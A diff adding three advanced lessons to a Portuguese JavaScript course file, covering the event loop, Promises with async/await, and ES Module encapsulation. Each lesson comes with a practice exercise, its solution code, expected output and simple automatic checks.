+          "level": "avancado",
+          "estimatedMinutes": 22,
+          "objectives": [
+            "Traçar exatamente a ordem de execução entre código síncrono, Microtasks e Macrotasks.",
+            "Entender que `Promise.resolve().then(...)` e `queueMicrotask(...)` executam antes de `setTimeout(..., 0)`.",
+            "Evitar bloqueio da Call Stack em interfaces web."
+          ],
+          "contentMarkdown": "# Event Loop: Microtasks vs Macrotasks\n\nMesmo com `setTimeout(fn, 0)`, um callback de timer **nunca** interrompe código síncrono nem fura a fila das **Microtasks**.\n\n## Ordem de Prioridade do Event Loop\n\n1. **Código síncrono na Call Stack** executa até a pilha esvaziar completamente.\n2. **Microtask Queue**: todas as microtasks pendentes (`Promise.then/catch/finally`, continuações após `await`, `queueMicrotask`) são executadas em sequência até a fila ficar **vazia**. Se uma microtask agendar outra microtask, ela também roda antes do próximo timer!\n3. **Renderização (se necessário)** e **Macrotask Queue**: o Event Loop pega **uma** macrotask (`setTimeout`, evento de clique, mensagem) e repete o ciclo.\n\n```js\nconsole.log(\"1: síncrono\");\nsetTimeout(() => console.log(\"4: macrotask setTimeout\"), 0);\nPromise.resolve().then(() => console.log(\"3: microtask Promise\"));\nconsole.log(\"2: síncrono final\");\n```",
+          "keyTakeaways": [
+            "Código síncrono sempre roda primeiro até a Call Stack esvaziar.",
+            "A fila de Microtasks (`Promise`, `queueMicrotask`) é drenada inteiramente antes de cada Macrotask (`setTimeout`).",
+            "Evite loops pesados síncronos na thread principal para não congelar cliques e renderização."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Simulador de Ordem do Event Loop",
+            "instructions": "Escreva um script que registre em um array `ordem` (e imprima no console) exatamente a sequência correta usando: 1) um log síncrono inicial, 2) um `setTimeout(..., 0)` (macrotask), 3) uma `Promise.resolve().then(...)` (microtask), 4) uma chamada `queueMicrotask(...)`, e 5) um log síncrono final. Ao final, verifique que `Promise` e `queueMicrotask` executaram antes do `setTimeout`.",
+            "files": {
+              "filename": "app.js",
+              "html": "<div class=\"loop\">\n  <h3>Ordem do Event Loop</h3>\n  <ol id=\"ordem-log\"></ol>\n</div>",
+              "css": ".loop { font-family: system-ui, sans-serif; padding: 14px; border: 1px solid #cbd5e1; border-radius: 8px; }",
+              "code": "const ordem = [];\nfunction registrar(etapa) {\n  ordem.push(etapa);\n  console.log(etapa);\n}\n\n// TODO: combine síncrono, setTimeout(..., 0), Promise.resolve().then e queueMicrotask\nregistrar(\"1-sync-inicio\");\n"
+            },
+            "solutionCode": "const ordem = [];\nconst listaEl = document.querySelector(\"#ordem-log\");\n\nfunction registrar(etapa) {\n  ordem.push(etapa);\n  console.log(etapa);\n  if (listaEl) {\n    const li = document.createElement(\"li\");\n    li.textContent = etapa;\n    listaEl.appendChild(li);\n  }\n}\n\nregistrar(\"1-sync-inicio\");\n\nsetTimeout(() => {\n  registrar(\"5-macrotask-timeout\");\n  console.log(`Sequência final: ${ordem.join(\" -> \")}`);\n}, 0);\n\nPromise.resolve().then(() => {\n  registrar(\"3-microtask-promise\");\n});\n\nqueueMicrotask(() => {\n  registrar(\"4-microtask-queue\");\n});\n\nregistrar(\"2-sync-fim\");\n",
+            "expectedConsoleOutput": [
+              "1-sync-inicio",
+              "2-sync-fim",
+              "3-microtask-promise",
+              "4-microtask-queue",
+              "5-macrotask-timeout"
+            ],
+            "checks": [
+              {
+                "id": "js-m4-01-c1",
+                "description": "Agenda Macrotask com setTimeout",
+                "type": "code-includes",
+                "target": "setTimeout("
+              },
+              {
+                "id": "js-m4-01-c2",
+                "description": "Agenda Microtasks com Promise.resolve().then e queueMicrotask",
+                "type": "code-regex",
+                "target": "Promise\\.resolve\\(\\)\\.then[\\s\\S]*queueMicrotask"
+              },
+              {
+                "id": "js-m4-01-c3",
+                "description": "Executa código síncrono antes das microtasks",
+                "type": "output-includes",
+                "target": "2-sync-fim"
+              },
+              {
+                "id": "js-m4-01-c4",
+                "description": "Executa microtasks antes da macrotask",
+                "type": "output-includes",
+                "target": "3-microtask-promise"
+              }
+            ]
+          }
+        },
+        {
+          "id": "js-m4-02-promises-async-await",
+          "title": "Promises, Promise.all, async/await e Tratamento de Erros",
+          "level": "avancado",
+          "estimatedMinutes": 25,
+          "objectives": [
+            "Criar e consumir Promises usando `async/await` com tratamento robusto via `try/catch/finally`.",
+            "Distinguir execução sequencial desnecessária de execução paralela com `Promise.all` e `Promise.allSettled`.",
+            "Garantir que falhas em APIs (`!res.ok`) ou rejeições sejam capturadas sem *UnhandledPromiseRejection*."
+          ],
+          "contentMarkdown": "# Promises, `async/await` e Concorrência\n\n`async/await` é açúcar sintático elegante sobre **Promises**. Toda função marcada com `async` retorna automaticamente uma `Promise`.\n\n## Evite \"Waterfalls\" Sequenciais Desnecessários\n\nSe duas requisições são independentes, dar `await` em uma e depois na outra dobra o tempo total de espera. Use **`Promise.all`**:\n\n```js\n// Lento (sequencial):\n// const user = await buscarUser();\n// const posts = await buscarPosts();\n\n// Rápido (paralelo):\nconst [user, posts] = await Promise.all([buscarUser(), buscarPosts()]);\n```\n\n## Resiliência com `Promise.allSettled`\n\nSe um dos serviços puder falhar sem derrubar os outros, `Promise.allSettled` aguarda todas as Promises e entrega `{ status: \"fulfilled\", value }` ou `{ status: \"rejected\", reason }`.\n\n## Tratamento de Erros com `try/catch/finally`\n\nSempre envolva chamadas `await` em `try/catch` na camada de orquestração e use `finally` para desligar estados de carregamento (`carregando = false`).",
+          "keyTakeaways": [
+            "Use `Promise.all` para tarefas assíncronas independentes em paralelo.",
+            "Use `Promise.allSettled` quando quiser coletar sucessos e falhas individuais sem abortar tudo.",
+            "Sempre trate rejeições com `try/catch` (ou `.catch()`) para evitar rejeições não tratadas."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Orquestrador Paralelo com Promise.allSettled e try/catch",
+            "instructions": "Dados os simuladores assíncronos `buscarPerfil()` (resolve), `buscarPermissoes()` (resolve) e `buscarMetricasFalhando()` (rejeita), implemente `async function carregarPainel()`: use `Promise.all` para perfil+permissões dentro de `try/catch`, e `Promise.allSettled` para incluir também a chamada que falha sem quebrar o painel. Imprima os resultados no console.",
+            "files": {
+              "filename": "app.js",
+              "html": "<div class=\"panel\">\n  <h3>Painel Assíncrono</h3>\n  <p id=\"status-painel\">Carregando...</p>\n</div>",
+              "css": ".panel { font-family: system-ui, sans-serif; padding: 14px; border: 1px solid #cbd5e1; border-radius: 8px; }",
+              "code": "function buscarPerfil() {\n  return Promise.resolve({ nome: \"Clara\" });\n}\nfunction buscarPermissoes() {\n  return Promise.resolve([\"ler\", \"escrever\"]);\n}\nfunction buscarMetricasFalhando() {\n  return Promise.reject(new Error(\"Serviço de métricas offline\"));\n}\n\nasync function carregarPainel() {\n  // TODO: Promise.all + Promise.allSettled + try/catch/finally\n}\n\ncarregarPainel();\n"
+            },
+            "solutionCode": "function buscarPerfil() {\n  return Promise.resolve({ nome: \"Clara\" });\n}\nfunction buscarPermissoes() {\n  return Promise.resolve([\"ler\", \"escrever\"]);\n}\nfunction buscarMetricasFalhando() {\n  return Promise.reject(new Error(\"Serviço de métricas offline\"));\n}\n\nasync function carregarPainel() {\n  const statusEl = document.querySelector(\"#status-painel\");\n  try {\n    const [perfil, permissoes] = await Promise.all([buscarPerfil(), buscarPermissoes()]);\n    console.log(`Perfil: ${perfil.nome} | Permissões: ${permissoes.length}`);\n\n    const resultados = await Promise.allSettled([buscarMetricasFalhando(), buscarPerfil()]);\n    const falhas = resultados.filter((r) => r.status === \"rejected\").length;\n    console.log(`AllSettled concluído | Falhas isoladas: ${falhas}`);\n\n    if (statusEl) {\n      statusEl.textContent = `Pronto para ${perfil.nome}`;\n      statusEl.setAttribute(\"data-carregado\", \"ok\");\n    }\n  } catch (err) {\n    console.error(\"Erro crítico:\", err);\n  } finally {\n    console.log(\"Ciclo de carregamento finalizado\");\n  }\n}\n\ncarregarPainel();\n",
+            "expectedConsoleOutput": [
+              "Perfil: Clara | Permissões: 2",
+              "AllSettled concluído | Falhas isoladas: 1",
+              "Ciclo de carregamento finalizado"
+            ],
+            "checks": [
+              {
+                "id": "js-m4-02-c1",
+                "description": "Usa async/await com Promise.all e Promise.allSettled",
+                "type": "code-regex",
+                "target": "async\\s+function[\\s\\S]*Promise\\.all\\([\\s\\S]*Promise\\.allSettled\\("
+              },
+              {
+                "id": "js-m4-02-c2",
+                "description": "Trata erros com try/catch/finally",
+                "type": "code-regex",
+                "target": "try\\s*\\{[\\s\\S]*catch\\s*\\([\\s\\S]*finally\\s*\\{"
+              },
+              {
+                "id": "js-m4-02-c3",
+                "description": "Isola a falha com Promise.allSettled sem abortar",
+                "type": "output-includes",
+                "target": "AllSettled concluído | Falhas isoladas: 1"
+              }
+            ]
+          }
+        },
+        {
+          "id": "js-m4-03-modulos-encapsulamento",
+          "title": "ES Modules (import/export) e Encapsulamento Modular",
+          "level": "avancado",
+          "estimatedMinutes": 20,
+          "objectives": [
+            "Compreender a sintaxe oficial de ES Modules (`export`, `export default`, `import`, `import * as`).",
+            "Entender por que módulos têm escopo isolado, executam em *strict mode* e são avaliados uma única vez (singleton).",
+            "Aplicar encapsulamento modular para expor apenas uma API pública limpa."
+          ],
+          "contentMarkdown": "# ES Modules e Encapsulamento Modular\n\nAntes do ES2015, o JavaScript dependia de variáveis globais ou padrões como IIFE (*Immediately Invoked Function Expression*) e CommonJS. Hoje, **ES Modules (ESM)** é o padrão universal nos navegadores e no Node.js.\n\n## Sintaxe de ES Modules\n\n```js\n// arquivo: matematica.js\nconst FATOR_PRIVADO = 1.1; // invisível fora do módulo!\nexport function aplicarTaxa(valor) {\n  return Number((valor * FATOR_PRIVADO).toFixed(2));\n}\nexport default function formatarBRL(valor) {\n  return `R$ ${valor.toFixed(2)}`;\n}\n\n// arquivo: main.js\nimport formatarBRL, { aplicarTaxa } from \"./matematica.js\";\n```\n\n## Propriedades Fundamentais de ESM\n\n1. **Escopo próprio**: nada vaza para `window` ou `globalThis`.\n2. **Strict mode automático**: erros silenciosos (como atribuir a variável não declarada) lançam `ReferenceError`.\n3. **Análise estática**: permite *tree-shaking* (remoção de código morto por ferramentas como Vite/Rollup).\n4. **Live bindings & Singleton**: um módulo importado em vários arquivos é executado apenas uma vez.\n\n> No playground de arquivo único abaixo, praticamos o princípio de módulo encapsulado (estado privado + interface pública congelada com `Object.freeze`) para executar diretamente no sandbox sem exigir servidor HTTP múltiplo.",
+          "keyTakeaways": [
+            "ES Modules (`import`/`export`) são o padrão oficial tanto no navegador (`<script type=\"module\">`) quanto no Node.js.",
+            "Módulos rodam sempre em `strict mode` e não poluem o escopo global.",
+            "Exponha apenas a API pública necessária e mantenha constantes/estados auxiliares privados no módulo."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Módulo Encapsulado com API Pública Imutável",
+            "instructions": "Simule um módulo financeiro encapsulado usando uma função fábrica imediatamente invocada (`const ModuloFinanceiro = (() => { ... })()`) com variável privada `TAXA_SERVICO = 0.1`, expondo apenas `{ calcularTotal, formatar }` congelado com `Object.freeze(...)`. Verifique que `ModuloFinanceiro.TAXA_SERVICO` é `undefined` e que a API pública funciona corretamente.",
+            "files": {
+              "filename": "app.js",
+              "html": "<div class=\"mod\">\n  <h3>API Pública do Módulo</h3>\n  <p id=\"mod-saida\"></p>\n</div>",
+              "css": ".mod { font-family: system-ui, sans-serif; padding: 14px; border: 1px solid #cbd5e1; border-radius: 8px; }",
+              "code": "\"use strict\";\nconst ModuloFinanceiro = (() => {\n  const TAXA_SERVICO = 0.1;\n  // TODO: implemente calcularTotal(valor) e formatar(valor) e retorne Object.freeze({ ... })\n  return Object.freeze({});\n})();\n\nconsole.log(\"Implemente ModuloFinanceiro\");\n"
+            },
+            "solutionCode": "\"use strict\";\nconst ModuloFinanceiro = (() => {\n  const TAXA_SERVICO = 0.1;\n\n  function calcularTotal(valor) {\n    return Number((valor * (1 + TAXA_SERVICO)).toFixed(2));\n  }\n\n  function formatar(valor) {\n    return `R$ ${valor.toFixed(2)}`;\n  }\n\n  return Object.freeze({ calcularTotal, formatar });\n})();\n\nconst total = ModuloFinanceiro.calcularTotal(200);\nconst texto = ModuloFinanceiro.formatar(total);\n\nconsole.log(`Total formatado: ${texto}`);\nconsole.log(`Taxa privada exposta: ${ModuloFinanceiro.TAXA_SERVICO}`);\nconsole.log(`API congelada: ${Object.isFrozen(ModuloFinanceiro)}`);\n\nconst out = document.querySelector(\"#mod-saida\");\nif (out) out.textContent = texto;\n",
+            "expectedConsoleOutput": [
+              "Total formatado: R$ 220.00",
+              "Taxa privada exposta: undefined",
+              "API congelada: true"
+            ],
+            "checks": [
+              {
+                "id": "js-m4-03-c1",
+                "description": "Congela a API pública do módulo com Object.freeze",
+                "type": "code-includes",
+                "target": "Object.freeze"
+              },
+              {
+                "id": "js-m4-03-c2",
+                "description": "Calcula e formata R$ 220.00",
+                "type": "output-includes",
+                "target": "Total formatado: R$ 220.00"
+              },
+              {
+                "id": "js-m4-03-c3",
+                "description": "Mantém constante interna privada inacessível",
+                "type": "output-includes",
+                "target": "Taxa privada exposta: undefined"
+              }
+            ]
+          }
+        }
+      ]
+    }
+  ]
+}
